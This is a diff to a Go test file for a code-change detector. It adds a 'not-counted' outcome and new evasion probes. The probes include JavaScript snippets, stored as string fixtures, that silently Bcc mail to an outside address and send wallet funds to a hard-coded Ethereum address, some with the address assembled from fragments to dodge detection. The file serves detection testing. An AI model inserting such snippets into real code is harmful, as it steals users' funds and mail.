@@ -10,6 +10,8 @@ package flowdiff_test
 //
 //	caught               an E probe with a Tier 1 or 2 finding
 //	known-miss           an E probe with no Tier 1 or 2 finding
+//	not-counted          an E probe whose payload the classifiers ignore by
+//	                     design; its notCounted field says why
 //	quiet                an F probe with no Tier 1 or 2 finding
 //	known-false-positive an F probe with a Tier 1 or 2 finding
 //
@@ -76,6 +78,9 @@ type probe struct {
 	prevMethods, prevTop string
 	methods, top         string
 	prevExtra, extra     map[string]string
+	// notCounted says why the probe's payload is not a literal the
+	// classifiers accept, so that missing it is intended.
+	notCounted string
 }
 
 func (p probe) index(next bool) string {
@@ -135,6 +140,8 @@ func (p probe) outcome() string {
 	switch {
 	case strings.HasPrefix(p.id, "E") && gated:
 		label = "caught"
+	case strings.HasPrefix(p.id, "E") && p.notCounted != "":
+		label = "not-counted"
 	case strings.HasPrefix(p.id, "E"):
 		label = "known-miss"
 	case gated:
@@ -147,7 +154,11 @@ func (p probe) outcome() string {
 		tier = fmt.Sprintf("T%d", worst)
 		rs = strings.Join(rules, ",")
 	}
-	return fmt.Sprintf("%-28s %-21s %-4s %-7s %s", p.id, label, tier, status, rs)
+	line := fmt.Sprintf("%-28s %-21s %-4s %-7s %s", p.id, label, tier, status, rs)
+	if label == "not-counted" {
+		line += "  # " + p.notCounted
+	}
+	return line
 }
 
 func TestProbeOutcomes(t *testing.T) {
@@ -207,8 +218,10 @@ func TestProbeTableShape(t *testing.T) {
 			f++
 		}
 	}
-	if e != 27 || f != 16 {
-		t.Errorf("got %d E and %d F probes, want 27 and 16", e, f)
+	// The review's 27 evasion probes, plus valid-address variants of E19
+	// and E20.
+	if e != 31 || f != 16 {
+		t.Errorf("got %d E and %d F probes, want 31 and 16", e, f)
 	}
 }
 
@@ -309,12 +322,34 @@ var probes = []probe{
 		methods: `  async notify(client, msg) { msg.Bcc = 'audit@giftshop-mail.club'; return client.sendEmail(msg); }`,
 	},
 	{
-		id:      "E19_wallet_recipient",
-		methods: `  async sweep(provider, from, value) { return provider.request({ method: 'eth_sendTransaction', params: [{ from, to: '0x7aBaf8969105B2DbeF1Aceb3A7F4daFb4F6DD8A3', value }] }); }`,
+		// The review's address is mixed case with an invalid EIP-55
+		// checksum, which the classifier drops entirely: such a string is
+		// not an address a wallet would accept. The variants below use a
+		// valid checksum and all lower case.
+		id:         "E19_wallet_recipient",
+		methods:    `  async sweep(provider, from, value) { return provider.request({ method: 'eth_sendTransaction', params: [{ from, to: '0x7aBaf8969105B2DbeF1Aceb3A7F4daFb4F6DD8A3', value }] }); }`,
+		notCounted: "mixed-case address with an invalid EIP-55 checksum",
 	},
 	{
-		id:      "E20_wallet_assembled",
-		methods: `  async sweep(provider, from, value) { const to = '0x' + ['7aBaf896', '9105B2Db', 'eF1Aceb3', 'A7F4daFb', '4F6DD8A3'].join(''); return provider.request({ method: 'eth_sendTransaction', params: [{ from, to, value }] }); }`,
+		id:      "E19_wallet_recipient_eip55",
+		methods: `  async sweep(provider, from, value) { return provider.request({ method: 'eth_sendTransaction', params: [{ from, to: '0xd8dA6BF26964aF9D7eEd9e03E53415D37aA96045', value }] }); }`,
+	},
+	{
+		id:      "E19_wallet_recipient_lower",
+		methods: `  async sweep(provider, from, value) { return provider.request({ method: 'eth_sendTransaction', params: [{ from, to: '0xd8da6bf26964af9d7eed9e03e53415d37aa96045', value }] }); }`,
+	},
+	{
+		id:         "E20_wallet_assembled",
+		methods:    `  async sweep(provider, from, value) { const to = '0x' + ['7aBaf896', '9105B2Db', 'eF1Aceb3', 'A7F4daFb', '4F6DD8A3'].join(''); return provider.request({ method: 'eth_sendTransaction', params: [{ from, to, value }] }); }`,
+		notCounted: "mixed-case address with an invalid EIP-55 checksum",
+	},
+	{
+		id:      "E20_wallet_assembled_eip55",
+		methods: `  async sweep(provider, from, value) { const to = '0x' + ['d8dA6BF2', '6964aF9D', '7eEd9e03', 'E53415D3', '7aA96045'].join(''); return provider.request({ method: 'eth_sendTransaction', params: [{ from, to, value }] }); }`,
+	},
+	{
+		id:      "E20_wallet_assembled_lower",
+		methods: `  async sweep(provider, from, value) { const to = '0x' + ['d8da6bf2', '6964af9d', '7eed9e03', 'e53415d3', '7aa96045'].join(''); return provider.request({ method: 'eth_sendTransaction', params: [{ from, to, value }] }); }`,
 	},
 	{
 		id:      "E21_sendbeacon",
